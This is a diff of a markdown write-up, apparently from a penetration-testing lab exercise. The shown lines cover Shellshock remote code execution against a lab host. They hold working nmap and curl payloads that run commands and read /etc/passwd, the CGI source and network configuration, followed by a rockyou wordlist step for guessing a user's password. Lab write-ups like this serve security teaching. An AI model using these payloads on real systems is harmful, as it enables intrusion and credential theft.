@@ -20,20 +20,21 @@ For this part we just looked more into what those nmap scans showed up what appl
 **Part 4 Remote Code Execution Vulnerability**
 *Now using shellshock we are going to try and extract multiple things
 
-whoami
+* whoami
 sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /usr/bin/whoami" 10.0.5.23
-major and minor realse of the kernel
+* major and minor realse of the kernel
 sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /bin/uname -a" 10.0.5.23
-This technique exposes the OS release
+* This technique exposes the OS release
 curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/cat /etc/redhat-release' bash -s :'' http://10.0.5.23/cgi-bin/status
-Now based off of that we need to get the following using the same commands
+* Now based off of that we need to get the following using the same commands
 The Contents of /etc/passwd
 curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/cat /etc/passwd-' bash -s :'' http://10.0.5.23/cgi-bin/status
 The Code behind the status cgi
 curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/cat /var/www/cgi-bin/status' bash -s :'' http://10.0.5.23/cgi-bin/status
 The results of running ifconfig
 curl -H 'User-Agent: () { :; }; echo ; echo ; /sbin/ifconfig' bash -s :'' http://10.0.5.23/cgi-bin/status
-Part 5 - The Foothold
+
+**Part 5 - The Foothold**
 We found a user in our /etc/passwd shell-schock named "samwise" and that who is we are going to target
 From here we want to use zcat command to make a list of possible passwords
 zcat /usr/share/wordlists/rockyou.txt.gz| grep -i samwise >> listofpasswords.txt
